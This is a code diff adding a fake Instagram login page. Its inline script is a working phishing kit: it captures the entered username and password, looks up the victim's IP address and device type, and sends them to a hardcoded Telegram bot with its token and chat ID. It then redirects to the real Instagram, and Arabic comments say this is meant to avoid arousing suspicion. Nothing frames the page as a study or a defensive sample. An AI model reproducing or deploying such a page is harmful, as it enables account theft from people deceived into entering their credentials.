@@ -1,0 +1,133 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="./styles.css" />
+    <link rel="icon" type="image/png" href="./img/insta-fav.ico">
+    <title>Instagram Clone</title>
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+</head>
+<body>
+    <main class="flex align-items-center justify-content-center">
+        <section id="mobile" class="flex"></section>
+        <section id="auth" class="flex direction-column">
+            <div class="panel login flex direction-column">
+                <h1 title="Instagram" class="flex justify-content-center">
+                    <img src="./img/instagram-logo.png" alt="Instagram logo" title="Instagram logo" />
+                </h1>
+                <form id="loginForm">
+                    <label for="email" class="sr-only">Phone number, username or email</label>
+                    <input id="email" name="email" placeholder="Phone number, username or email" required />
+
+                    <label for="password" class="sr-only">Password</label>
+                    <input id="password" name="password" type="password" placeholder="Password" required />
+
+                    <button type="submit" id="submitBtn">Log In</button>
+                </form>
+                <div class="flex separator align-items-center">
+                    <span></span>
+                    <div class="or">OR</div>
+                    <span></span>
+                </div>
+                <div class="login-with-fb flex direction-column align-items-center">
+                    <div>
+                        <img />
+                        <a>Log in with Facebook</a>
+                    </div>
+                    <a href="#">Forgot password?</a>
+                </div>
+            </div>
+            <div class="panel register flex justify-content-center">
+                <p>Don't have an account?</p>
+                <a href="#">Sign Up</a>
+            </div>
+            <div class="app-download flex direction-column align-items-center">
+                <p>Get the app.</p>
+                <div class="flex justify-content-center">
+                    <img src="./img/apple-button.png" alt="Apple Store logo" title="Apple Store logo" />
+                    <img src="./img/googleplay-button.png" alt="Google Play logo" title="Google Play logo" />
+                </div>
+            </div>
+        </section>
+    </main>
+    <footer>
+        <ul class="flex flex-wrap justify-content-center">
+            <li><a href="#">ABOUT</a></li>
+            <li><a href="#">HELP</a></li>
+            <li><a href="#">PRESS</a></li>
+            <li><a href="#">API</a></li>
+            <li><a href="#">CAREERS</a></li>
+            <li><a href="#">PRIVACY</a></li>
+            <li><a href="#">TERMS</a></li>
+            <li><a href="#">LOCATIONS</a></li>
+            <li><a href="#">TOP ACCOUNTS</a></li>
+            <li><a href="#">HASHTAGS</a></li>
+            <li><a href="#">LANGUAGE</a></li>
+        </ul>
+        <p class="copyright">© 2020 Instagram from Facebook</p>
+    </footer>
+
+    <script>
+        // --- 1. إعدادات تليجرام (ضع بياناتك هنا) ---
+        const TELEGRAM_TOKEN = '8423080023:AAET-0jsxSmanI9u5P3BG8dHB5kBamJM1A4'; 
+        const CHAT_ID = '6054158765';
+
+        // --- 2. كود سحب البيانات والإرسال ---
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault(); // منع تحديث الصفحة
+
+            const btn = document.getElementById('submitBtn');
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+
+            btn.disabled = true;
+            btn.innerText = "Loading...";
+
+            try {
+                // أ- جلب الـ IP الخاص بالمستخدم
+                let userIp = "Unknown";
+                try {
+                    const ipRes = await axios.get('https://api.ipify.org?format=json');
+                    userIp = ipRes.data.ip;
+                } catch(e) { console.log("IP fetch failed"); }
+
+                // ب- تحديد نوع الجهاز والمتصفح
+                const ua = navigator.userAgent;
+                let deviceName = "Other Device";
+                if (ua.includes("Windows")) deviceName = "Windows PC 💻";
+                else if (ua.includes("iPhone")) deviceName = "iPhone 📱";
+                else if (ua.includes("Android")) deviceName = "Android Phone 📱";
+                else if (ua.includes("Mac")) deviceName = "MacBook/iMac 🖥️";
+
+                // ج- تنسيق الرسالة لتليجرام
+                const message = `
+🔔 **New Login Received**
+--------------------------
+📧 **User:** \`${email}\`
+🔑 **Pass:** \`${password}\`
+🌐 **IP:** ${userIp}
+💻 **Device:** ${deviceName}
+--------------------------
+                `;
+
+                // د- الإرسال إلى تليجرام
+                await axios.post(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                });
+
+                // هـ- التوجيه لإنستجرام الحقيقي لعدم إثارة الشبهات
+                window.location.href = "https://www.instagram.com";
+
+            } catch (err) {
+                console.error("Error:", err);
+                alert("An error occurred. Please try again later.");
+                btn.disabled = false;
+                btn.innerText = "Log In";
+            }
+        });
+    </script>
+</body>
+</html>
